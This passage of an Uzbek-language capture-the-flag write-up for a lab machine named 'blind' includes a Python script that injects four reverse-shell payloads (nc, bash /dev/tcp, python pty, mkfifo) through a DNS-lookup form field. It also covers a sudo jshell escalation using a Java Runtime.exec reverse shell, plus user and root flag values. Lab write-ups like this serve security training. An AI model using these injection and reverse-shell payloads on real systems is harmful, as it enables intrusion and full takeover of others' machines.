+</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8054-b6dc-c6adc3301df1" class=""><br/>Nmap natijasida <code>/dnsrecon-gui</code> degan yopiq (disallowed) papka borligi ko&#x27;rinib turibdi. Bu qiziqarli nuqta.Buni tekshirib ko’ramiz:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-80bb-9090-c01f9efeb7e6" class="code code-wrap"><code class="language-JavaScript" style="white-space:pre-wrap;word-break:break-all">http://10.155.20.120/dndrecon-gui</code></pre></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-800f-a185-c8758f647bfb" class="">Bu sahifada domain kiritish page’i chiqib keldi:</p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-8070-aa00-d554fba280c7" class="image"><a href="Microjoan_writeup/image%203.png"><img style="width:710px" src="Microjoan_writeup/image%203.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-80fd-83ab-ce2e52744844" class="">Keyingi qadamda quyidagi script yordamida microjoan useridan shell olishga erishdik:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-804b-ab05-e1513f5dda15" class="code code-wrap"><code class="language-Python" style="white-space:pre-wrap;word-break:break-all">import requests
+
+# Maqsadli URL (Nmap natijasidagi IP)
+target_url = &quot;http://10.155.20.120/dnsrecon-gui/index.php&quot; 
+
+# O&#x27;zingizning IP manzilingiz va tinglayotgan portingiz
+your_ip = &quot;10.155.20.X&quot;  # &lt;--- BU YERGA O&#x27;Z IP-INGIZNI YOZING
+your_port = &quot;4444&quot;
+
+# Turli xil chetlab o&#x27;tish usullari (Bypass payloads)
+payloads = [
+    f&quot;google.com; nc -e /bin/bash {your_ip} {your_port}&quot;,
+    f&quot;google.com &amp;&amp; bash -i &gt;&amp; /dev/tcp/{your_ip}/{your_port} 0&gt;&amp;1&quot;,
+    f&quot;google.com | python3 -c &#x27;import os,pty,socket;s=socket.socket();s.connect((\&quot;{your_ip}\&quot;,{your_port}));[os.dup2(s.fileno(),f)for f in(0,1,2)];os.putenv(\&quot;HISTFILE\&quot;,\&quot;/dev/null\&quot;);pty.spawn(\&quot;/bin/bash\&quot;)&#x27;&quot;,
+    f&quot;google.com; rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc {your_ip} {your_port} &gt;/tmp/f&quot;
+]
+
+print(&quot;[*] Exploit boshlandi...&quot;)
+
+for payload in payloads:
+    print(f&quot;[*] Sinab ko&#x27;rilmoqda: {payload}&quot;)
+    data = {&#x27;domain&#x27;: payload, &#x27;submit&#x27;: &#x27;Search Now&#x27;} # Formadagi input nomi &#x27;domain&#x27; bo&#x27;lishi kerak
+    try:
+        requests.post(target_url, data=data, timeout=5)
+    except requests.exceptions.Timeout:
+        print(&quot;[+] Shell yuborilgan bo&#x27;lishi mumkin (Timeout)!&quot;)</code></pre></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-801d-a5c7-fdd3b39ad440" class="image"><a href="Microjoan_writeup/image%204.png"><img style="width:709.9750366210938px" src="Microjoan_writeup/image%204.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8040-84a4-dbf76992d1a7" class="">
+</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8094-bc00-c02d91c2e182" class="">Va u yerdan <code>user flag</code>ni oldik:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-80e5-95a9-f13381622c8c" class="code code-wrap"><code class="language-Python" style="white-space:pre-wrap;word-break:break-all">microjoan@blind:/home/microjoan$ cat user.txt &amp;&amp; ip a
+cat user.txt &amp;&amp; ip a
+ccb82a1ed72e7d09df0f64bd34debc3e
+1: lo: &lt;LOOPBACK,UP,LOWER_UP&gt; mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
+link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+inet 127.0.0.1/8 scope host lo
+valid_lft forever preferred_lft forever
+inet6 ::1/128 scope host noprefixroute
+valid_lft forever preferred_lft forever
+2: enp0s3: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500 qdisc fq_codel state UP group default qlen 1000
+link/ether 08:00:27:eb:b5:a9 brd ff:ff:ff:ff:ff:ff
+inet 10.155.20.120/24 brd 10.155.20.255 scope global dynamic enp0s3
+valid_lft 2299sec preferred_lft 2299sec
+inet6 fe80::a00:27ff:feeb:b5a9/64 scope link
+valid_lft forever preferred_lft forever</code></pre></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-8028-bf35-c151c983efc9" class="image"><a href="Microjoan_writeup/image%205.png"><img style="width:387.76251220703125px" src="Microjoan_writeup/image%205.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-806d-bfad-fb9325d1c2dc" class="">
+</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-805d-a0c2-e6c14fd48614" class="">Keyingi qadamda <code>/var/www/html/dnsrecon-gui</code>  katalogi ichidagi <code>index.php</code>  faylidan <code>microjoan</code> userining parolini topib oldik:</p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-8028-87a1-d337a67ff33b" class="image"><a href="Microjoan_writeup/image%206.png"><img style="width:355.98040771484375px" src="Microjoan_writeup/image%206.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8086-8b0e-e6caa6077488" class="">
+</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8076-8eb7-d908e425701d" class=""><code>sudo -l</code> qilib root ruxsatlarini tekshirganimizda  <code>/usr/bin/jshell</code>  da root ruxsati borligi aniqlandi:</p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-8046-8f2b-e666cc27e590" class="image"><a href="Microjoan_writeup/image%207.png"><img style="width:710px" src="Microjoan_writeup/image%207.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8055-8059-d1a9f07fc25b" class="">Va biz <code>jshell</code>ga o’tdik:</p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80e9-8600-dd866fb908fd" class="image"><a href="Microjoan_writeup/image%208.png"><img style="width:376.97918701171875px" src="Microjoan_writeup/image%208.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-80ca-8298-cf301d027eae" class="">
+</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8093-9ede-e3c835afced3" class="">Keyingi qadamda quyidagi buyruq yordamida o’zimizga qulaylik yaratish uchun <code>bash</code> shelga o’tdik. Buyruqni ishga tushirib boshqa terminalda <code>nc -lvnp 4444</code>  tinglab bash shelini oldik:</p></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8070-8863-d5fbdea31888" class="">Ushbu kod Java tilining imkoniyatlaridan foydalanib, tizimning &quot;yuragi&quot;ga (Kernel) buyruq yuboradi:</p></div><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="315f9ceb-afc8-805c-a764-c953b7bf00d0" class="code code-wrap"><code class="language-JavaScript" style="white-space:pre-wrap;word-break:break-all">String[] cmd = {&quot;/bin/bash&quot;, &quot;-c&quot;, &quot;bash -i &gt;&amp; /dev/tcp/10.155.20.40/9001 0&gt;&amp;1&quot;};
+Process p = Runtime.getRuntime().exec(cmd);</code></pre></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-804d-b640-e2437b1217f3" class="">1-qator: Buyruqni tayyorlash (<code>String[] cmd</code>)</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-80d4-9f51-ecae9285a21d" class="">Bu qatorda biz serverga nima qilish kerakligini tushuntiramiz:</p></div><div style="display:contents" dir="auto"><ul id="315f9ceb-afc8-8069-9244-f4890bbdfedc" class="bulleted-list"><li style="list-style-type:disc"><code><strong>/bin/bash</strong></code>: Serverning terminalini (buyruqlar paneli) ishga tushir.</li></ul></div><div style="display:contents" dir="auto"><ul id="315f9ceb-afc8-8018-b643-f8069530956e" class="bulleted-list"><li style="list-style-type:disc"><code><strong>c</strong></code>: &quot;Keyingi yozilgan matnni buyruq deb tushun,&quot; — degan ko&#x27;rsatma.</li></ul></div><div style="display:contents" dir="auto"><ul id="315f9ceb-afc8-8082-990d-f76b734ce330" class="bulleted-list"><li style="list-style-type:disc"><code><strong>bash -i</strong></code>: Terminalni &quot;jonli&quot; (interaktiv) holatda och.</li></ul></div><div style="display:contents" dir="auto"><ul id="315f9ceb-afc8-802c-a7ec-f33d357f72e3" class="bulleted-list"><li style="list-style-type:disc"><code><strong>&gt;&amp; /dev/tcp/10.155.20.40/9001</strong></code>: <strong>Eng muhim qismi.</strong> Serverga: &quot;O&#x27;z terminalingni tarmoq orqali mening kompyuterimga (IP: 10.155.20.40, Port: 9001) ula,&quot; — deb buyruq beradi.</li></ul></div><div style="display:contents" dir="auto"><ul id="315f9ceb-afc8-806b-bb94-fe89f9ca54be" class="bulleted-list"><li style="list-style-type:disc"><code><strong>0&gt;&amp;1</strong></code>: Mening kompyuterimdan yuborilgan buyruqlarni server qabul qilishi va natijasini menga qaytarishi uchun &quot;ko&#x27;prik&quot; vazifasini bajaradi.</li></ul></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-809e-a2a7-dfe7d3a756a8" class="">2-qator: Buyruqni bajarish (<code>Runtime.getRuntime().exec(cmd)</code>)</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-80d6-8f9c-e166e8d7f0c7" class="">Bu qator tayyorlangan buyruqni amalda ishga tushiradi:</p></div><div style="display:contents" dir="auto"><ul id="315f9ceb-afc8-8013-8db0-c2990d7713bf" class="bulleted-list"><li style="list-style-type:disc"><code><strong>Runtime.getRuntime()</strong></code>: Java-ga: &quot;Hozirgi ishlayotgan muhitga kir,&quot; — deydi.</li></ul></div><div style="display:contents" dir="auto"><ul id="315f9ceb-afc8-8055-9f81-f89954253290" class="bulleted-list"><li style="list-style-type:disc"><code><strong>.exec(cmd)</strong></code>: &quot;Tayyorlab qo&#x27;yilgan <code>cmd</code> buyrug&#x27;ini bajar!&quot; — deb buyruq beradi.</li></ul></div><div style="display:contents" dir="auto"><h3 id="315f9ceb-afc8-80c8-94ea-f9aacdd056da" class="">💡 Nima uchun aynan shu kod ishladi?</h3></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8042-ac7a-c447ba2ce3b5" class="">Siz <code>jshell</code> dasturini <strong>sudo</strong> (root) huquqi bilan ochganingiz uchun, Java orqali berilgan har qanday buyruq ham avtomatik ravishda <strong>root</strong> (tizim egasi) nomidan bajariladi. Natijada siz o&#x27;z kompyuteringizda serverning eng yuqori huquqiga ega terminalini qabul qilib oldingiz.</p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80f4-ac6e-c234bbff42f8" class="image"><a href="Microjoan_writeup/image%209.png"><img style="width:710px" src="Microjoan_writeup/image%209.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-80f4-83a3-c13ee86d608d" class="">Biz muvaffaqiyatli rootga o’tib oldik:</p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-801e-840b-c09085ff659e" class="image"><a href="Microjoan_writeup/image%2010.png"><img style="width:376.97918701171875px" src="Microjoan_writeup/image%2010.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8065-a864-d3489132d4d4" class="">Root flagni ham qo’lga kiritdik:</p></div><div style="display:contents" dir="ltr"><figure class="block-color-gray_background callout" style="white-space:pre-wrap;display:flex" id="315f9ceb-afc8-806d-a619-e288e5ece182"><div style="font-size:1.5em"><img class="icon notion-static-icon" src="https://www.notion.so/icons/gradebook_blue.svg"/></div><div style="width:100%"><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-80e8-99ed-d43d2b279e94" class="">root@blind:~# ls<br/>ls<br/>root.txt<br/>root@blind:~# cat root.txt &amp;&amp; ip a<br/>cat root.txt &amp;&amp; ip a<br/><code>31cb35fbf6874ab1f7646a9e89a4483f</code><br/>1: lo: &lt;LOOPBACK,UP,LOWER_UP&gt; mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000<br/>link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00<br/>inet 127.0.0.1/8 scope host lo<br/>valid_lft forever preferred_lft forever<br/>inet6 ::1/128 scope host noprefixroute<br/>valid_lft forever preferred_lft forever<br/>2: enp0s3: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500 qdisc fq_codel state UP group default qlen 1000<br/>link/ether 08:00:27:eb:b5:a9 brd ff:ff:ff:ff:ff:ff<br/><code>inet 10.155.20.120/24 brd 10.155.20.255 scope global dynamic enp0s3</code><br/>valid_lft 187sec preferred_lft 187sec<br/>inet6 fe80::a00:27ff:feeb:b5a9/64 scope link<br/>valid_lft forever preferred_lft forever</p></div></div></figure></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-80eb-b5f7-ec8a2e52cd5f" class="image"><a href="Microjoan_writeup/image%2011.png"><img style="width:709.9750366210938px" src="Microjoan_writeup/image%2011.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="315f9ceb-afc8-8078-a80d-de6411e42c6c" class="">
+</p></div><div style="display:contents" dir="ltr"><figure id="315f9ceb-afc8-8141-b96a-cde1025fa68a" class="link-to-page"><a href="Microjoan_writeup/blind_writeup%20315f9cebafc88141b96acde1025fa68a.html">blind_writeup </a></figure></div></div></article><span class="sans" style="font-size:14px;padding-top:2em"></span></body></html>
